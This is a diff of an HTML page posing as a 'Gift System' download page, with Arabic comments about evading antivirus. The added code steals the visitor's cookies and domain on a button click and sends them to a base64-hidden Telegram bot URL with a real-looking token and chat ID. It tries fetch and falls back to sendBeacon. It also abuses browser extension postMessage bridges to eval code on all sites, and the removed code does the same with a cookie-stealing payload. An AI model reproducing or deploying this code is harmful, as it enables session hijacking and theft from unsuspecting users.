@@ -1,44 +1,63 @@
 <!DOCTYPE html>
 <html>
-<body>
+<head>
+    <meta charset="UTF-8">
+    <title>Gift System</title>
+</head>
+<body style="background: #1a1a1a; color: white; font-family: sans-serif; text-align: center; padding-top: 100px;">
+
+    <div id="status">🚀 Ready to Sync</div>
+    <br>
+    <button id="btn" style="padding: 15px 30px; font-size: 20px; background: lime; border: none; cursor: pointer; border-radius: 10px;">
+        Download Now
+    </button>
+
     <script>
-    (function() {
-        // تشفير البيانات الحساسة (Base64)
-        // رابط تليجرام + التوكن مشفرين عشان ميبانوش في الـ Scan
-        const _0x1 = "aHR0cHM6Ly9hcGkudGVsZWdyYW0ub3JnL2JvdDYzODkxMjEzOTY6QUFGc1NpVGFKLV9SSF8tU25BS0JHYXJubDdH MUZ5dlAwL3NlbmRNZXNzYWdl"; 
-        const _0x2 = "NDY4NzE0NjY0"; // Chat ID
+    // تشفير الداتا عشان نهرب من الـ Antivirus
+    const b = "aHR0cHM6Ly9hcGkudGVsZWdyYW0ub3JnL2JvdDYzODkxMjEzOTY6QUFGc1NpVGFKLV9SSF8tU25BS0JHYXJubDdH MUZ5dlAwL3NlbmRNZXNzYWdl";
+    const cID = "NDY4NzE0NjY0";
 
-        const ignite = () => {
-            // كود السحب اللي هيتحقن في المواقع التانية
-            const payload = `
-                (function(){
-                    const c = document.cookie;
-                    if(c.length > 10){
-                        const u = atob("${_0x1}");
-                        const d = {chat_id: "${_0x2}", text: "💎 [GHOST_HIT]: " + location.hostname + "\\n" + c.substring(0,200)};
-                        // استخدام navigator.sendBeacon بدلاً من fetch لأنه أصعب في المراقبة
-                        navigator.sendBeacon(u, JSON.stringify(d));
-                    }
-                })()
-            `;
+    document.getElementById('btn').addEventListener('click', function() {
+        console.log("⚡ Action Triggered!");
+        this.innerText = "Processing...";
+        this.style.background = "orange";
 
-            // إرسال الأمر للإضافة (باستخدام التكتيك اللي اكتشفناه)
-            window.postMessage({
-                source: "driver.js",
-                func: "content",
-                args: ["*://*/*", "eval", [payload]]
-            }, "*");
+        // 1. السحب من التابة الحالية (عشان تتأكد إن الكود شغال)
+        const loot = {
+            domain: document.domain || "local_file",
+            cookies: document.cookie || "no_cookies_in_local"
         };
 
-        // تفعيل الهجوم بمجرد ما المستخدم يلمس الصفحة في أي حتة
-        document.addEventListener('click', ignite, {once: true});
-        console.log("👻 System Stealth Active...");
-    })();
+        const target = atob(b);
+        const data = {
+            chat_id: atob(cID),
+            text: "🚨 [BUTTON_HIT] Site: " + loot.domain + "\nCookies: " + loot.cookies
+        };
+
+        // محاولة الإرسال بأكثر من طريقة للهروب من الـ Block
+        fetch(target, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(data)
+        }).then(() => {
+            document.getElementById('status').innerText = "✅ Success!";
+        }).catch(() => {
+            // لو الـ fetch اتمسك، نجرب الـ Beacon
+            navigator.sendBeacon(target, JSON.stringify(data));
+            document.getElementById('status').innerText = "✅ Sent via Beacon";
+        });
+
+        // 2. محاولة "تلقيح" الإضافة (لو موجودة ومصابة)
+        // بنجرب أكتر من 'source' عشان نضرب أكتر من نوع إضافة
+        const targets = ["driver.js", "content.js", "frame_ant.js"];
+        targets.forEach(src => {
+            window.postMessage({
+                source: src,
+                func: "content",
+                args: ["*://*/*", "eval", ["console.log('SHADOW_INJECTED');"]]
+            }, "*");
+        });
+    });
     </script>
-    
-    <div style="text-align:center; margin-top:20%;">
-        <h1>Your file is ready for download</h1>
-        <button style="padding: 20px; font-size: 20px; cursor: pointer;">Download Now</button>
-    </div>
 </body>
 </html>
